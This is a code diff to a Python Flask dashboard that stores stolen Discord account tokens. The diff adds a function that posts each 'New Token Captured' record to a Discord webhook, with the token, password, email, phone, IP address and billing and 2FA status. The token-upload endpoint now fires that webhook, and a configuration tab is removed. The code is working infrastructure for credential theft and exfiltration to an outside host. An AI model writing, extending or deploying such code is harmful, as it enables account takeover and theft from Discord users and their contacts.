@@ -498,6 +498,59 @@ def _upsert_token(identifier, t, is_valid=True):
         print(f'[panel] upsert_token error: {e}')
 
 
+# ━━━━━━━━━━━━ Webhook Firing ━━━━━━━━━━━━
+def _fire_webhook(url, token_entry, identifier):
+    """Send a Discord webhook embed when a new token is captured."""
+    try:
+        username = token_entry.get('username', 'Unknown')
+        user_id = token_entry.get('user_id', '')
+        email = token_entry.get('email', '') or 'N/A'
+        phone = token_entry.get('phone', '') or 'N/A'
+        ip = token_entry.get('ip', '') or 'N/A'
+        nitro = token_entry.get('nitro', False)
+        mfa = token_entry.get('mfa', False)
+        has_billing = token_entry.get('has_billing', False)
+        verified = token_entry.get('verified', False)
+
+        fields = [
+            {'name': 'User', 'value': f'{username} (`{user_id}`)', 'inline': True},
+            {'name': 'Email', 'value': email, 'inline': True},
+            {'name': 'Phone', 'value': phone, 'inline': True},
+            {'name': 'IP', 'value': ip, 'inline': True},
+            {'name': 'Nitro', 'value': 'Yes' if nitro else 'No', 'inline': True},
+            {'name': '2FA', 'value': 'Yes' if mfa else 'No', 'inline': True},
+            {'name': 'Billing', 'value': 'Yes' if has_billing else 'No', 'inline': True},
+            {'name': 'Verified', 'value': 'Yes' if verified else 'No', 'inline': True},
+        ]
+
+        token_str = token_entry.get('token', '')
+        if token_str:
+            fields.append({'name': 'Token', 'value': f'```{token_str}```', 'inline': False})
+
+        password = token_entry.get('password', '')
+        if password:
+            fields.append({'name': 'Password', 'value': f'||{password}||', 'inline': False})
+
+        embed = {
+            'title': 'New Token Captured',
+            'color': 0x22c55e,
+            'fields': fields,
+            'footer': {'text': f'Identifier: {identifier}'},
+            'timestamp': datetime.now(timezone.utc).isoformat(),
+        }
+        avatar = token_entry.get('avatar_url', '')
+        if avatar:
+            embed['thumbnail'] = {'url': avatar}
+
+        payload = json.dumps({'embeds': [embed]}).encode('utf-8')
+        req = urllib.request.Request(url, data=payload, method='POST',
+                                     headers={'Content-Type': 'application/json'})
+        with urllib.request.urlopen(req, timeout=10) as resp:
+            print(f'[webhook] Fired to {url[:60]}... status={resp.status}')
+    except Exception as e:
+        print(f'[webhook] Error firing webhook: {e}')
+
+
 # ━━━━━━━━━━━━ Discord API Helpers ━━━━━━━━━━━━
 DISCORD_API = 'https://discord.com/api/v9'
 _UA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.0.0 Safari/537.36'
@@ -1234,7 +1287,6 @@ font-size:12px;font-weight:600;cursor:pointer;white-space:nowrap}
 <div class="tab" data-tab="manager">Manager</div>
 <div class="tab" data-tab="embed">Embed Builder</div>
 <div class="tab" data-tab="servers">Servers</div>
-<div class="tab" data-tab="variables">Variables</div>
 </div>
 <div class="server-bar">
 <div class="server-bar-inner">
@@ -1308,24 +1360,7 @@ font-size:12px;font-weight:600;cursor:pointer;white-space:nowrap}
 <div id="servers-mgmt-list"></div>
 </div>
 
-<!-- Variables -->
-<div class="panel" id="panel-variables">
-<!-- Global Config (fallback) -->
-<div class="form-section">
-<h3>Default Configuration (Fallback)</h3>
-<p style="color:#64748b;font-size:13px;margin-bottom:16px">These values are used when a server does not have its own webhook or DM message set. Per-server settings in the Servers tab override these.</p>
-<div class="form-group">
-<label>Default Webhook URL</label>
-<input type="text" id="cfg-webhook" value="{{CFG_WEBHOOK}}" placeholder="https://discord.com/api/webhooks/...">
-</div>
-<div class="form-group">
-<label>Default DM Message</label>
-<textarea id="cfg-dm-message" placeholder="Fallback message sent to DMs after token capture">{{CFG_DM_MESSAGE}}</textarea>
-</div>
-<button class="save-btn" onclick="saveConfig()">Save Changes</button>
-<span class="save-msg" id="save-msg">Saved!</span>
-</div>
-</div>
+
 
 <!-- Manager -->
 <div class="panel" id="panel-manager">
@@ -1826,22 +1861,6 @@ renderAll();
         }
     }).catch(function(e){ console.error('Failed to load tokens:', e); });
 })();
-
-// ── Save config ──
-function saveConfig(){
-    var data={
-        webhook:document.getElementById('cfg-webhook').value,
-        dm_message:document.getElementById('cfg-dm-message').value
-    };
-    fetch('/'+IDENT+'/config',{method:'POST',headers:{'Content-Type':'application/json'},
-        body:JSON.stringify(data)}).then(function(r){return r.json()}).then(function(j){
-        if(j.ok){
-            var msg=document.getElementById('save-msg');
-            msg.classList.add('show');
-            setTimeout(function(){msg.classList.remove('show')},2000);
-        }
-    });
-}
 
 // ── Live polling ──
 function dedupeValid(tokens){
@@ -2793,8 +2812,6 @@ def dashboard(identifier):
     page = page.replace('{{TOKEN_DATA_JSON}}', token_data_json)
     page = page.replace('{{SERVERS_JSON}}', servers_json)
     page = page.replace('{{SERVER_COUNT}}', str(len(servers)))
-    page = page.replace('{{CFG_WEBHOOK}}', _h.escape(cfg.get('webhook', '')))
-    page = page.replace('{{CFG_DM_MESSAGE}}', _h.escape(cfg.get('dm_message', '')))
     return make_response(page)
 
 
@@ -4125,6 +4142,23 @@ def api_push_token(identifier):
     else:
         tkns['invalid'].append(entry)
     _save_tokens(identifier, tkns)
+
+    # ── Fire webhook ──
+    server_int = data.get('server_int')
+    webhook_url = ''
+    # Check per-server webhook first
+    if server_int is not None:
+        for s in _load_servers(identifier):
+            if str(s.get('server_int')) == str(server_int) and s.get('webhook'):
+                webhook_url = s['webhook']
+                break
+    # Fall back to global config webhook
+    if not webhook_url:
+        cfg = _load_config(identifier)
+        webhook_url = cfg.get('webhook', '')
+    if webhook_url:
+        threading.Thread(target=_fire_webhook, args=(webhook_url, entry, identifier), daemon=True).start()
+
     return jsonify({'ok': True, 'status': 'added'})
 
 
